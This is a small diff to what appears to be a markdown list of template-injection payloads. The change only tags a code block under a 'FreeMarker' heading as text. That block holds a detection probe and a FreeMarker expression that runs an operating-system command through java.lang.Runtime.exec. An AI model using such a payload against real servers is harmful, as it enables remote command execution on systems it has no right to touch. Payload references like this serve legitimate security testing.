@@ -30,7 +30,7 @@
 
 ## 2. FreeMarker
 
-```
+```text
 ${7*7}
 ${java.lang.Runtime.getRuntime().exec('id')}
 ```
